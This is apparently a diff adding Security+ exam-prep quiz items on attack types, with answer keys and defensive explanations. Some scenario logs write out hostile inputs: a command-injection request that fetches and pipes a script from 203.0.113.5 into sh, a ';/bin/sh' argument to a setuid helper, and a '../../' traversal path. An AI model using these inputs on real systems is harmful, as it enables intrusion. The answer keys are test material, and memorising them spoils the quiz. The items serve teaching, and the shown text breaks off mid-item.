@@ -1,0 +1,526 @@
+- id: q-2.4-081
+  topics: [2.4/malware-attacks, 2.4/malware-attacks/trojan]
+  lesson: 2.4-malware-and-physical-attacks#malware-attacks
+  style: scenario
+  difficulty: 2
+  seconds: 60
+  stem: "A free \"PDF merger\" does its job, and at the same time it sends saved browser passwords to a server. Which kind of malware is it?"
+  choices:
+    - { id: a, text: "A worm", why: "It would spread by itself through the network, without any help.", tempting: "It works in secret.", when: "Right for a program that copies itself to other computers." }
+    - { id: b, text: "A Trojan", correct: true, why: "It pretends to be a useful program, and the user installs it himself." }
+    - { id: c, text: "Bloatware", why: "This is unnecessary software, and it usually does not steal anything.", tempting: "It came along with something useful.", when: "Right for trial versions on a new laptop." }
+    - { id: d, text: "A rootkit", why: "It would hide deep in the system, and nothing here shows this.", tempting: "It works unnoticed.", when: "Right if files and processes were hidden." }
+  explanation: "The name describes the disguise. What a Trojan does afterwards is a second question: steal, spy, open a back door. The protection is the source: programs only from an approved store."
+  clues: ["does its job", "at the same time"]
+  misconception: trojan-spreads
+  refs: [comptia-sy0-701]
+- id: q-2.4-082
+  topics: [2.4/malware-attacks/worm]
+  lesson: 2.4-malware-and-physical-attacks#worm
+  style: first-action
+  difficulty: 4
+  seconds: 90
+  scenario: "```\n13:00  1 infected host     13:05  9 infected hosts     13:10  74 infected hosts\nCommon sign: outgoing connections to port 445 on random internal addresses\n```"
+  stem: "Which measure slows this down FASTEST?"
+  choices:
+    - { id: a, text: "Send a mail asking everybody not to open attachments", why: "Nobody has to open anything here.", tempting: "Attachments spread malware.", when: "Right for a virus in documents." }
+    - { id: b, text: "Update the patterns of the virus scanner during the night", why: "In five minutes, the number grows eightfold.", tempting: "The scanner should recognize it.", when: "Right as a step after the spread has been stopped." }
+    - { id: c, text: "Block port 445 between the network segments and the clients", correct: true, why: "The worm loses its way, no matter which computers are already infected." }
+    - { id: d, text: "Reinstall the first infected computer", why: "The 73 other computers go on spreading it.", tempting: "It is where everything began.", when: "Right during the cleanup, after the evidence is secured." }
+  explanation: "With a worm, first take away the way, and then clean up. Cut the network at prepared places: segments, host firewalls, VPN. Then patch the gap, because otherwise clean computers are infected again."
+  clues: ["1, 9, 74", "port 445"]
+  misconception: virus-vs-worm
+  refs: [comptia-sy0-701]
+- id: q-2.4-083
+  topics: [2.4/malware-attacks/virus, 2.4/malware-attacks/worm]
+  lesson: 2.4-malware-and-physical-attacks#virus
+  style: comparison
+  difficulty: 2
+  seconds: 60
+  stem: "Which statement about viruses and worms is correct?"
+  choices:
+    - { id: a, text: "A worm needs a file that somebody opens, and a virus spreads by itself", why: "The two descriptions are swapped here.", tempting: "Both of them spread.", when: "Right in the opposite order." }
+    - { id: b, text: "A virus attacks only Windows computers, and a worm attacks only servers", why: "The system does not make the difference.", tempting: "Many viruses were written for Windows.", when: "Right in no case." }
+    - { id: c, text: "A virus deletes files, and a worm encrypts them until a ransom has been paid", why: "The damage does not define the two names.", tempting: "Both can cause damage.", when: "Right in no case." }
+    - { id: d, text: "A virus needs a file to be opened, and a worm spreads by itself", correct: true, why: "This is why worms can infect a whole network overnight." }
+  explanation: "Ask how it gets to the next computer: with a host file and a person (virus), or over the network without help (worm). What it does there is a different question."
+  clues: ["correct"]
+  misconception: virus-vs-worm
+  refs: [comptia-sy0-701]
+- id: q-2.4-084
+  topics: [2.4/malware-attacks/spyware, 2.4/malware-attacks/keylogger]
+  lesson: 2.4-malware-and-physical-attacks#spyware
+  style: log-interpretation
+  difficulty: 3
+  seconds: 80
+  scenario: "```\nProcess \"kbdhelper\"  reads: keyboard input of all windows\n                     writes: C:\\Users\\Public\\kb.dat   (grows by 4 KB per hour)\n                     sends:  kb.dat to 203.0.113.140 at 18:00 every day\n```"
+  stem: "What is it, and what has to be done after its removal?"
+  choices:
+    - { id: a, text: "A keylogger: change all the passwords typed on it", correct: true, why: "Everything typed since the infection has to be considered known." }
+    - { id: b, text: "A backup program: nothing, because it saves only small amounts", why: "No backup records the keyboard of all windows.", tempting: "It copies data regularly.", when: "Right in no case." }
+    - { id: c, text: "A keylogger: nothing more, because it has been removed", why: "The passwords are already with the attacker.", tempting: "The danger on the computer is gone.", when: "Right in no case." }
+    - { id: d, text: "A worm: all the computers in the network have to be reinstalled", why: "Nothing shows that it spreads.", tempting: "It uses the network.", when: "Right for a real spread to others." }
+  explanation: "Removing malware ends the theft and does not bring anything back. Think of what was typed: passwords, card numbers, letters. Change passwords on a different device, and end all the open sessions."
+  clues: ["keyboard input", "after its removal"]
+  misconception: delete-malware-done
+  refs: [comptia-sy0-701]
+- id: q-2.4-085
+  topics: [2.4/malware-attacks/rootkit]
+  lesson: 2.4-malware-and-physical-attacks#rootkit
+  style: best-answer
+  difficulty: 3
+  seconds: 70
+  stem: "Why is it not enough to delete the files that a scanner finds after a rootkit infection?"
+  choices:
+    - { id: a, text: "The files come back, because every scanner makes a copy of them", why: "Scanners put files into quarantine and do not bring them back.", tempting: "Files do reappear in some cases.", when: "Right in no case." }
+    - { id: b, text: "The system itself shows a false picture", correct: true, why: "A rootkit controls what the scanner gets to see." }
+    - { id: c, text: "The scanner needs an additional license for a rootkit", why: "Licenses do not decide on what is visible.", tempting: "Special tools exist for it.", when: "Right in no case." }
+    - { id: d, text: "The files belong to the operating system and are needed by all the users", why: "The files of a rootkit are foreign files.", tempting: "They pretend to be system files.", when: "Right in no case." }
+  explanation: "A system with a rootkit cannot be trusted any more. Examine it from outside, for example with a boot medium, and then install it again from a clean source. Think of the firmware, too."
+  clues: ["not enough", "rootkit"]
+  misconception: delete-malware-done
+  refs: [comptia-sy0-701]
+- id: q-2.4-086
+  topics: [2.4/malware-attacks/logic-bomb]
+  lesson: 2.4-malware-and-physical-attacks#logic-bomb
+  style: scenario
+  difficulty: 3
+  seconds: 70
+  stem: "In a company's payroll program, a reviewer finds: \"if employee 4711 is missing from the list, delete all the tables\". What is this?"
+  choices:
+    - { id: a, text: "A race condition", why: "This is about the order of two actions at the same time.", tempting: "There is a condition in the text.", when: "Right for two requests at the same moment." }
+    - { id: b, text: "A worm", why: "The code does not spread to other systems.", tempting: "It would destroy a lot of data.", when: "Right for a program that copies itself." }
+    - { id: c, text: "A logic bomb", correct: true, why: "The harmful part waits for a condition, here the author's dismissal." }
+    - { id: d, text: "A normal check for missing data records", why: "No useful check deletes all the tables.", tempting: "Programs react to missing data.", when: "Right if it only sent a message." }
+  explanation: "Logic bombs are usually planted by insiders. Reviews by a second person, separation of duties in releases, and backups help against them. After a dismissal, look at the code changes of the last months."
+  clues: ["if employee 4711 is missing"]
+  misconception: one-indicator-proof
+  refs: [comptia-sy0-701]
+- id: q-2.4-087
+  topics: [2.4/malware-attacks/bloatware]
+  lesson: 2.4-malware-and-physical-attacks#bloatware
+  style: control-selection
+  difficulty: 2
+  seconds: 50
+  stem: "A school buys 200 tablets with 30 preinstalled games and trial programs. What is the BEST way to handle them?"
+  choices:
+    - { id: a, text: "Leave the programs, because the manufacturer has checked them", why: "They still need updates and collect data.", tempting: "They came from a known company.", when: "Right in no case." }
+    - { id: b, text: "Ask the pupils to delete what they do not need", why: "200 different states would be the result.", tempting: "Everybody can press a button.", when: "Right in no case." }
+    - { id: c, text: "Return the tablets, because they are infected with malware", why: "Bloatware is annoying and usually no malware.", tempting: "Nobody ordered the programs.", when: "Right if a real infection were found." }
+    - { id: d, text: "Install a clean image of its own before the tablets are handed out", correct: true, why: "Fewer programs mean fewer gaps, less data collection and more storage." }
+  explanation: "Bloatware increases the attack surface without a benefit. An image or a device management system brings all the devices into the same known state, now and after every reset."
+  clues: ["preinstalled", "BEST way"]
+  misconception: trojan-spreads
+  refs: [comptia-sy0-701]
+- id: q-2.4-088
+  topics: [2.4/malware-attacks/ransomware]
+  lesson: 2.4-malware-and-physical-attacks#ransomware
+  style: next-action
+  difficulty: 4
+  seconds: 90
+  stem: "Ransomware has been stopped on 40 servers. The backups are intact. What has to be clear BEFORE the restore begins?"
+  choices:
+    - { id: a, text: "How the attackers got in, and if they still are", correct: true, why: "Otherwise the restored servers will be encrypted again." }
+    - { id: b, text: "Whether the attackers would give a discount on the ransom", why: "With intact backups, nobody needs their key.", tempting: "Negotiating is common in such cases.", when: "Right in no case with intact backups." }
+    - { id: c, text: "Which employee opened the message, so that he can be dismissed", why: "This does not close the way in.", tempting: "The beginning is important.", when: "Right in no case." }
+    - { id: d, text: "Whether new servers with more memory should be bought", why: "The restore can take place on the existing ones.", tempting: "Everything is being rebuilt anyway.", when: "Right for a planned replacement later." }
+  explanation: "First the way in and back doors, then all the passwords, then the restore in a clean network, the most important systems first. Backups can also contain the malware, so choose a point in time before the entry."
+  clues: ["BEFORE the restore"]
+  misconception: delete-malware-done
+  refs: [comptia-sy0-701]
+- id: q-2.4-089
+  topics: [2.4/physical-attacks/radio-frequency-identification-cloning]
+  lesson: 2.4-malware-and-physical-attacks#radio-frequency-identification-rfid-cloning
+  style: control-selection
+  difficulty: 3
+  seconds: 70
+  stem: "Badges of an old type can be copied from a distance of a few centimeters. Which replacement removes the cause?"
+  choices:
+    - { id: a, text: "Badges with a longer number printed on the front", why: "A longer number is copied just as quickly.", tempting: "Longer numbers are harder to guess.", when: "Right against guessing." }
+    - { id: b, text: "Badges that answer a new cryptographic question every time", correct: true, why: "A recorded answer is useless the next time." }
+    - { id: c, text: "Badges in a different color for each department", why: "The reader does not see the color, and the copy works.", tempting: "Guards could recognize colors.", when: "Right as a help for people." }
+    - { id: d, text: "Badges that are replaced by the same type every year", why: "The new ones can be copied as well.", tempting: "Old copies would stop working.", when: "Right in no case as a solution to the cause." }
+  explanation: "Old badges send a fixed number, and new ones prove that they know a secret key without sending it. Until the replacement: covers against reading, a PIN at important doors, and cameras."
+  clues: ["removes the cause"]
+  misconception: one-indicator-proof
+  refs: [comptia-sy0-701]
+- id: q-2.4-090
+  topics: [2.4/physical-attacks/environmental, 2.4/physical-attacks/brute-force]
+  lesson: 2.4-malware-and-physical-attacks#environmental
+  style: comparison
+  difficulty: 2
+  seconds: 50
+  stem: "Which event is an ENVIRONMENTAL physical attack?"
+  choices:
+    - { id: a, text: "Someone breaks the lock of a server room with a hammer", why: "This is force against a barrier.", tempting: "It happens at the server room.", when: "Right as an example of physical brute force." }
+    - { id: b, text: "Someone copies the badge of an administrator in the train", why: "This is cloning and leaves the environment alone.", tempting: "It prepares the way into the room.", when: "Right as an example of RFID cloning." }
+    - { id: c, text: "Someone turns the heating of a server room up to the maximum", correct: true, why: "The surroundings are changed so that the devices fail." }
+    - { id: d, text: "Someone cuts the cable of a camera with pliers", why: "This is damage by force and not a change of the environment.", tempting: "A device fails.", when: "Right as an example of sabotage by force." }
+  explanation: "Environment means temperature, humidity, water, power, smoke. Sensors report changes before the devices fail. Controls for climate and power need the same protection as the servers themselves."
+  clues: ["ENVIRONMENTAL"]
+  misconception: one-indicator-proof
+  refs: [comptia-sy0-701]
+- id: q-2.4-091
+  topics: [2.4/network-attacks/distributed-denial-of-service/reflected, 2.4/network-attacks/distributed-denial-of-service/amplified]
+  lesson: 2.4-network-attacks#reflected
+  style: log-interpretation
+  difficulty: 4
+  seconds: 90
+  scenario: "```\nIncoming to 203.0.113.10\nfrom 4,800 different time servers, UDP source port 123\nsize of each packet: 468 bytes      request sent by us: none\n```"
+  stem: "What explains this traffic BEST?"
+  choices:
+    - { id: a, text: "The time servers have been infected by a worm and attack us together", why: "They only answer requests, as they are supposed to.", tempting: "4,800 servers take part.", when: "Right for a botnet of infected devices." }
+    - { id: b, text: "Our own servers are asking for the time too often", why: "No request was sent by our servers.", tempting: "The packets come from time servers.", when: "Right with outgoing requests in the log." }
+    - { id: c, text: "An attacker reads our traffic on the way to the time servers", why: "Reading does not create incoming packets.", tempting: "Time servers are involved.", when: "Right for an on-path attack." }
+    - { id: d, text: "Someone sent requests with our address as the sender", correct: true, why: "The time servers answer us, although we have asked nothing. This is a reflected attack." }
+  explanation: "Reflected: the answers go to the wrong address, because the sender was forged. Amplified: the answer is larger than the question. Often both are combined. The provider has to filter it before your line is full."
+  clues: ["source port 123", "request sent by us: none"]
+  misconception: reflected-vs-amplified
+  refs: [comptia-sy0-701]
+- id: q-2.4-092
+  topics: [2.4/network-attacks/distributed-denial-of-service]
+  lesson: 2.4-network-attacks#distributed-denial-of-service-ddos
+  style: next-action
+  difficulty: 3
+  seconds: 70
+  stem: "A web shop's line has 500 Mbit/s. An attack brings 9 Gbit/s. The administrator writes rules on the shop's own firewall. Why does this not help?"
+  choices:
+    - { id: a, text: "The line is already full before the packets reach the firewall", correct: true, why: "Only somebody in front of the line can filter, such as the provider or a DDoS service." }
+    - { id: b, text: "Firewalls cannot block packets that come from many addresses", why: "They can, as long as the packets arrive in a manageable amount.", tempting: "There are too many sources for single rules.", when: "Right in no case." }
+    - { id: c, text: "The rules take effect only after 24 hours", why: "Firewall rules take effect at once.", tempting: "DNS changes take some time.", when: "Right in no case." }
+    - { id: d, text: "The attack uses encrypted packets, which no firewall can count", why: "Counting does not need the content.", tempting: "Encryption hides content.", when: "Right in no case." }
+  explanation: "Compare the attack with the line and not with the firewall. Prepare before the attack: contract with a protection service, contact at the provider, a DNS name with a short lifetime for a quick change."
+  clues: ["500 Mbit/s", "9 Gbit/s"]
+  misconception: reflected-vs-amplified
+  refs: [comptia-sy0-701]
+- id: q-2.4-093
+  topics: [2.4/network-attacks/domain-name-system-attacks]
+  lesson: 2.4-network-attacks#domain-name-system-dns-attacks
+  style: troubleshooting
+  difficulty: 4
+  seconds: 90
+  scenario: "```\n> nslookup portal.fairhaven.example          (from home)      198.51.100.20\n> nslookup portal.fairhaven.example          (from the office) 203.0.113.250\nReal address of the portal: 198.51.100.20\n```"
+  stem: "Only office computers reach a forged page. Where should the team look FIRST?"
+  choices:
+    - { id: a, text: "At the web server of the portal and its certificates", why: "The right address leads to the genuine portal.", tempting: "The page is wrong.", when: "Right if everybody saw the forged page." }
+    - { id: b, text: "At the DNS server of the office and its cache", correct: true, why: "It gives a wrong answer, while the rest of the world gets the right one." }
+    - { id: c, text: "At the registration of the domain with the registrar", why: "A change there would be visible from home as well.", tempting: "The domain could have been stolen.", when: "Right if all the answers were wrong." }
+    - { id: d, text: "At the browsers' settings for pop-up windows", why: "Pop-ups do not change an address.", tempting: "The page appears in the browser.", when: "Right in no case." }
+  explanation: "Compare answers from different places. Wrong only here means: local DNS server, hosts file, or DHCP that hands out a foreign DNS server. Clear the cache, find the cause, and use DNSSEC validation."
+  clues: ["from home", "from the office"]
+  misconception: on-path-vs-replay
+  refs: [comptia-sy0-701]
+- id: q-2.4-094
+  topics: [2.4/network-attacks/wireless]
+  lesson: 2.4-network-attacks#wireless-attacks
+  style: scenario
+  difficulty: 3
+  seconds: 70
+  stem: "In a stadium, a second network with the name of the official Wi-Fi appears, with a stronger signal. Phones connect to it automatically. What is it called, and what protects the users?"
+  choices:
+    - { id: a, text: "A deauthentication attack; a longer password", why: "This disconnects devices, and it is often used before.", tempting: "Both concern Wi-Fi.", when: "Right for sudden disconnections." }
+    - { id: b, text: "Bluetooth sniffing; switching off Bluetooth", why: "This case is about Wi-Fi and not Bluetooth.", tempting: "Both are radio.", when: "Right for attacks over Bluetooth." }
+    - { id: c, text: "An evil twin; a VPN and encrypted pages", correct: true, why: "The forged access point can read and redirect everything that is not protected." }
+    - { id: d, text: "A replay attack; a new phone", why: "Nothing recorded is sent again here.", tempting: "Signals are used by an attacker.", when: "Right for a recorded message that is sent once more." }
+  explanation: "The name of a network proves nothing. In a company, WPA-Enterprise with a checked server certificate prevents the trick. For guests: switch off automatic connection, and use a VPN."
+  clues: ["same name", "stronger signal"]
+  misconception: on-path-vs-replay
+  refs: [comptia-sy0-701]
+- id: q-2.4-095
+  topics: [2.4/network-attacks/on-path, 2.4/network-attacks/credential-replay]
+  lesson: 2.4-network-attacks#on-path-attacks
+  style: comparison
+  difficulty: 3
+  seconds: 80
+  scenario: "Case 1: An attacker sits between a user and a server and changes the account number in a transfer while it is being sent.\nCase 2: An attacker uses a stolen session token the next day."
+  stem: "Which terms fit?"
+  choices:
+    - { id: a, text: "1 credential replay, 2 on-path attack", why: "The two descriptions are swapped here.", tempting: "Both abuse a connection.", when: "Right in the opposite order." }
+    - { id: b, text: "1 DNS poisoning, 2 brute force", why: "No wrong address was given, and nothing was guessed.", tempting: "Both are network or password attacks.", when: "Right in no case." }
+    - { id: c, text: "1 amplified DDoS, 2 downgrade", why: "Nothing was overloaded, and no weaker method was forced.", tempting: "Both terms belong to attacks.", when: "Right in no case." }
+    - { id: d, text: "1 on-path attack, 2 credential replay", correct: true, why: "One acts in the middle of a running connection, and the other uses something again later." }
+  explanation: "Against on-path attacks: encryption with a checked certificate. Against replay: short lifetimes, tokens bound to the device, and numbers that are used only once."
+  clues: ["while it is being sent", "the next day"]
+  misconception: on-path-vs-replay
+  refs: [comptia-sy0-701]
+- id: q-2.4-096
+  topics: [2.4/network-attacks/malicious-code]
+  lesson: 2.4-network-attacks#malicious-code-in-the-network
+  style: log-interpretation
+  difficulty: 4
+  seconds: 90
+  scenario: "```\n10.7.1.44 -> 10.7.1.9   tcp/443   \"GET /cgi-bin/;wget http://203.0.113.5/x.sh|sh\"\n10.7.1.9  -> 203.0.113.5 tcp/80   \"GET /x.sh\"      200\n10.7.1.9  -> 203.0.113.5 tcp/4444 established, 6 h\n```"
+  stem: "What does the second and third line show about 10.7.1.9?"
+  choices:
+    - { id: a, text: "The device is now connected to the attacker", correct: true, why: "It downloaded the script and has kept an open connection since then." }
+    - { id: b, text: "The attack failed, because the first line contains an error", why: "The error is the attack: the semicolon adds a command.", tempting: "The address looks broken.", when: "Right if no further lines followed." }
+    - { id: c, text: "The device installs an official update from its manufacturer", why: "The address comes from the attacker's command.", tempting: "Devices do download updates.", when: "Right for an address of the manufacturer." }
+    - { id: d, text: "The device is testing its connection to the internet", why: "A test does not last for six hours on port 4444.", tempting: "Devices do such tests.", when: "Right in no case." }
+  explanation: "Read network logs as a story: command, download, open connection. Isolate 10.7.1.9, and then ask about 10.7.1.44: it is internal, so it has probably been taken over already as well."
+  clues: ["GET /x.sh 200", "established, 6 h"]
+  misconception: no-logs-no-incident
+  refs: [comptia-sy0-701]
+- id: q-2.4-097
+  topics: [2.4/application-attacks/injection]
+  lesson: 2.4-application-crypto-and-password-attacks#injection
+  style: config-interpretation
+  difficulty: 4
+  seconds: 90
+  scenario: "```\nA  cursor.execute(\"SELECT * FROM users WHERE mail = '\" + mail + \"'\")\nB  cursor.execute(\"SELECT * FROM users WHERE mail = %s\", (mail,))\n```"
+  stem: "Why is B safe against SQL injection?"
+  choices:
+    - { id: a, text: "B checks whether the address contains the word SELECT", why: "No word is checked in this line.", tempting: "Filters are a well-known idea.", when: "Right in no case." }
+    - { id: b, text: "The value never becomes part of the command", correct: true, why: "Even an apostrophe in the address remains just a character." }
+    - { id: c, text: "B encrypts the address before it goes to the database", why: "Nothing is encrypted in this line.", tempting: "The \"%s\" looks mysterious.", when: "Right in no case." }
+    - { id: d, text: "B is shorter, so there is less space for an attack", why: "The length of a line has no influence.", tempting: "Less code often means fewer mistakes.", when: "Right in no case." }
+  explanation: "Command and data travel separately: this is the whole secret of parameterized queries. It works for every input, and nobody has to think of all the dangerous characters."
+  clues: ["%s", "(mail,)"]
+  misconception: csrf-vs-xss
+  refs: [comptia-sy0-701]
+- id: q-2.4-098
+  topics: [2.4/application-attacks/privilege-escalation]
+  lesson: 2.4-application-crypto-and-password-attacks#privilege-escalation
+  style: log-interpretation
+  difficulty: 4
+  seconds: 90
+  scenario: "```\n08:01 user=clerk2  groups=clerks\n08:14 user=clerk2  runs /opt/print/helper (setuid root) with argument \";/bin/sh\"\n08:14 new shell    uid=0(root) parent=/opt/print/helper\n```"
+  stem: "What happened?"
+  choices:
+    - { id: a, text: "An administrator logged in with his own account and password", why: "The shell was started by the helper program, and not by a login.", tempting: "uid=0 belongs to root.", when: "Right for a login as an administrator." }
+    - { id: b, text: "A user read the files of another clerk with the same rights", why: "He received higher rights, and not the rights of an equal.", tempting: "Both concern foreign rights.", when: "Right for horizontal escalation." }
+    - { id: c, text: "A user gained root rights through a program", correct: true, why: "This is vertical privilege escalation: from an ordinary account to the highest one." }
+    - { id: d, text: "The printer program printed a document as usual", why: "No printing job needs a shell with root rights.", tempting: "The program belongs to printing.", when: "Right in no case." }
+  explanation: "Programs that run with root rights are a favorite way up. Find them, remove the special right where it is not needed, and patch the rest. An alarm for \"shell started by a service\" catches many cases."
+  clues: ["uid=0(root)", "helper"]
+  misconception: one-indicator-proof
+  refs: [comptia-sy0-701]
+- id: q-2.4-099
+  topics: [2.4/application-attacks/forgery]
+  lesson: 2.4-application-crypto-and-password-attacks#forgery
+  style: control-selection
+  difficulty: 3
+  seconds: 80
+  stem: "A page of the attacker sends a hidden form to a shop where the victim is logged in. The victim's address is changed. Which measure in the shop prevents this BEST?"
+  choices:
+    - { id: a, text: "A longer password for the victim", why: "The victim is already logged in.", tempting: "Passwords protect accounts.", when: "Right against guessing." }
+    - { id: b, text: "Parameterized queries in the shop's database", why: "The request is valid and contains no SQL command.", tempting: "They stop many attacks.", when: "Right against SQL injection." }
+    - { id: c, text: "Encrypted transfer of the shop's pages", why: "The forged request is transferred encrypted as well.", tempting: "HTTPS is always useful.", when: "Right against listening on the network." }
+    - { id: d, text: "A secret random token in every form of the shop", correct: true, why: "The attacker's page does not know it, so the forged request is rejected." }
+  explanation: "Cross-site request forgery uses the victim's own login. Tokens, cookies with the attribute SameSite, and a new password question before important changes stop it."
+  clues: ["hidden form", "logged in"]
+  misconception: csrf-vs-xss
+  refs: [comptia-sy0-701]
+- id: q-2.4-100
+  topics: [2.4/application-attacks/directory-traversal]
+  lesson: 2.4-application-crypto-and-password-attacks#directory-traversal
+  style: troubleshooting
+  difficulty: 3
+  seconds: 80
+  stem: "The address /download?file=../../config/db.ini delivers the database password. Which correction is BEST?"
+  choices:
+    - { id: a, text: "The program accepts only names from a fixed list", correct: true, why: "A name with ../ is not on the list, no matter how it is written." }
+    - { id: b, text: "The file db.ini gets a different, longer name", why: "The attacker reads other files, and finds the new name as well.", tempting: "The old address would no longer work.", when: "Right in no case." }
+    - { id: c, text: "The program removes the characters \"../\" once", why: "The input \"....//\" becomes \"../\" after removal.", tempting: "The dangerous characters would be gone.", when: "Right in no case as the only measure." }
+    - { id: d, text: "The page is available only during working hours", why: "Attackers work during the day, too.", tempting: "It reduces the time.", when: "Right in no case." }
+  explanation: "Never build a path from an input. Use numbers or names that the program itself assigns to files. In addition, the web server's account should have no right to read files outside its folder."
+  clues: ["../../", "correction"]
+  misconception: csrf-vs-xss
+  refs: [comptia-sy0-701]
+- id: q-2.4-101
+  topics: [2.4/application-attacks/replay]
+  lesson: 2.4-application-crypto-and-password-attacks#replay
+  style: scenario
+  difficulty: 3
+  seconds: 70
+  stem: "A thief records the radio signal of a car key and sends it again an hour later. The car stays closed. Which protection does the car have?"
+  choices:
+    - { id: a, text: "An especially quiet radio signal", why: "The thief did manage to record it.", tempting: "Quiet signals are harder to receive.", when: "Right against recording from far away." }
+    - { id: b, text: "A code that changes with every use", correct: true, why: "The recorded signal has already been used up." }
+    - { id: c, text: "A longer code that always stays the same", why: "It could be repeated just as well.", tempting: "Long codes are harder to guess.", when: "Right against trying out." }
+    - { id: d, text: "An encryption of the signal without anything else", why: "An encrypted signal can also be recorded and repeated.", tempting: "Encryption sounds safe.", when: "Right in no case without a changing part." }
+  explanation: "Replay works with everything that is valid twice. Counters, time stamps and random numbers make each message unique. The same idea protects payments, logins and tokens."
+  clues: ["sends it again", "stays closed"]
+  misconception: on-path-vs-replay
+  refs: [comptia-sy0-701]
+- id: q-2.4-102
+  topics: [2.4/application-attacks/buffer-overflow]
+  lesson: 2.4-application-crypto-and-password-attacks#buffer-overflow
+  style: next-action
+  difficulty: 3
+  seconds: 80
+  stem: "A monitoring tool reports: the service \"scan2mail\" crashed 14 times tonight, each time after an input of about 9,000 characters from the same address. What is the right conclusion?"
+  choices:
+    - { id: a, text: "The service needs more memory: double it, and close the ticket", why: "Memory does not explain 14 inputs of the same length.", tempting: "Crashes are often caused by a lack of memory.", when: "Right with slowly growing consumption." }
+    - { id: b, text: "A user sends very long messages: ask him to be brief", why: "Nobody types 9,000 characters 14 times at night.", tempting: "Long texts exist.", when: "Right in no case." }
+    - { id: c, text: "Somebody is testing an overflow: block him, and update the service", correct: true, why: "Repeated crashes with very long inputs are typical of the search for a working attack." }
+    - { id: d, text: "Nothing, because a crashed service cannot be attacked", why: "A crash is often the step before success.", tempting: "The attack has obviously failed.", when: "Right in no case." }
+  explanation: "Crashes are security events, too. Keep the input for analysis, look for an update, and check whether one attempt succeeded: new processes, new connections, new files."
+  clues: ["crashed 14 times", "9,000 characters"]
+  misconception: one-indicator-proof
+  refs: [comptia-sy0-701]
+- id: q-2.4-103
+  topics: [2.4/cryptographic-attacks/downgrade]
+  lesson: 2.4-application-crypto-and-password-attacks#downgrade
+  style: log-interpretation
+  difficulty: 4
+  seconds: 90
+  scenario: "```\nClient hello:  TLS 1.3, 1.2 offered\n(on the way):  changed to \"TLS 1.0 only\"\nServer hello:  TLS 1.0 selected\n```"
+  stem: "What is happening, and what stops it?"
+  choices:
+    - { id: a, text: "A collision attack: the server needs a longer key", why: "No two inputs with the same hash are involved.", tempting: "Both concern cryptography.", when: "Right in no case." }
+    - { id: b, text: "A birthday attack: the client needs a new certificate", why: "This is about the probability of equal hashes.", tempting: "The name belongs to cryptographic attacks.", when: "Right in no case." }
+    - { id: c, text: "A normal negotiation: nothing has to be done", why: "Somebody on the way changed the offer.", tempting: "Both sides agree on a version in the end.", when: "Right without the change on the way." }
+    - { id: d, text: "A downgrade attack: the server must refuse old versions", correct: true, why: "What it does not support cannot be forced on it." }
+  explanation: "The attacker does not break the strong method. He makes sure that the weak one is used. Remove the weak ones on both sides. TLS 1.3 also protects its negotiation against changes."
+  clues: ["changed", "TLS 1.0 only"]
+  misconception: collision-vs-birthday
+  refs: [comptia-sy0-701]
+- id: q-2.4-104
+  topics: [2.4/cryptographic-attacks/collision, 2.4/cryptographic-attacks/birthday]
+  lesson: 2.4-application-crypto-and-password-attacks#collision
+  style: calculation
+  difficulty: 4
+  seconds: 90
+  stem: "A hash has 160 bits. How many attempts does somebody need roughly to find ANY two inputs with the same hash?"
+  choices:
+    - { id: a, text: "About 2^80", correct: true, why: "For any pair, the effort is about the square root of the number of possible values." }
+    - { id: b, text: "About 2^160", why: "This is the effort for finding a second input to one given hash.", tempting: "The hash has 160 bits.", when: "Right for a given target value." }
+    - { id: c, text: "About 160", why: "This is the number of bits and not of attempts.", tempting: "The number is in the question.", when: "Right in no case." }
+    - { id: d, text: "About 2^320", why: "This would be the square and not the root.", tempting: "Two inputs are needed.", when: "Right in no case." }
+  explanation: "In a group of 23 people, two have the same birthday with a chance of about 50%, although nobody was chosen before. In the same way, collisions are easier than expected. Therefore use 256 bits or more."
+  clues: ["ANY two", "160 bits"]
+  misconception: collision-vs-birthday
+  refs: [comptia-sy0-701]
+- id: q-2.4-105
+  topics: [2.4/password-attacks/spraying, 2.4/password-attacks/brute-force]
+  lesson: 2.4-application-crypto-and-password-attacks#password-spraying
+  style: log-interpretation
+  difficulty: 4
+  seconds: 90
+  scenario: "```\nA  user=m.ito      312 failures   passwords: all different\nB  user=(480 names)  1 failure each   password: always \"Spring2026!\"\n```"
+  stem: "Which statement is correct?"
+  choices:
+    - { id: a, text: "A is spraying, B is brute force, and an account lockout stops only B", why: "The two terms are swapped here.", tempting: "Both are attacks on passwords.", when: "Right in the opposite order." }
+    - { id: b, text: "A is brute force, B is spraying, and an account lockout stops only A", correct: true, why: "With one attempt per account, no counter reaches its limit." }
+    - { id: c, text: "Both are brute force, and an account lockout stops both of them", why: "The accounts in B are never locked.", tempting: "Both try passwords.", when: "Right in no case." }
+    - { id: d, text: "Both are mistakes by users who have forgotten their passwords", why: "480 people do not mistype the same password.", tempting: "People do forget passwords.", when: "Right for two or three failures by one person." }
+  explanation: "Against spraying: count failures per source and per password pattern, forbid common passwords, and use a second factor. The search in the log goes across all accounts and not only within one."
+  clues: ["1 failure each", "always \"Spring2026!\""]
+  misconception: brute-vs-spray
+  refs: [comptia-sy0-701]
+- id: q-2.4-106
+  topics: [2.4/indicators/account-lockout, 2.4/indicators]
+  lesson: 2.4-indicators#account-lockout
+  style: next-action
+  difficulty: 3
+  seconds: 80
+  stem: "60 accounts are locked within five minutes. The service desk wants to unlock them all at once. What should happen BEFORE that?"
+  choices:
+    - { id: a, text: "Double the number of permitted attempts for all the accounts", why: "The attacker would get more attempts.", tempting: "Fewer lockouts mean fewer calls.", when: "Right in no case during an attack." }
+    - { id: b, text: "Give all 60 people the same new password for today", why: "One stolen password would then open 60 accounts.", tempting: "They could work again quickly.", when: "Right in no case." }
+    - { id: c, text: "Find the source of the attempts, and block it", correct: true, why: "Otherwise the accounts are locked again in the next minute." }
+    - { id: d, text: "Switch off the lockout until the end of the week", why: "The attack would continue without any brake.", tempting: "The lockout is the visible problem.", when: "Right in no case." }
+  explanation: "A mass lockout is an indicator: attack, broken script, or a changed service password. The source tells which one it is. Attackers also cause lockouts on purpose, to stop work."
+  clues: ["60 accounts", "five minutes"]
+  misconception: one-indicator-proof
+  refs: [comptia-sy0-701]
+- id: q-2.4-107
+  topics: [2.4/indicators/concurrent-session-usage, 2.4/indicators/impossible-travel]
+  lesson: 2.4-indicators#concurrent-session-usage
+  style: comparison
+  difficulty: 3
+  seconds: 80
+  scenario: "Report 1: \"User k.adeyemi is active on 3 devices in 2 countries at 14:05.\"\nReport 2: \"User r.falk logged in from Oslo at 09:00 and from Lima at 09:25.\""
+  stem: "Which indicators are these?"
+  choices:
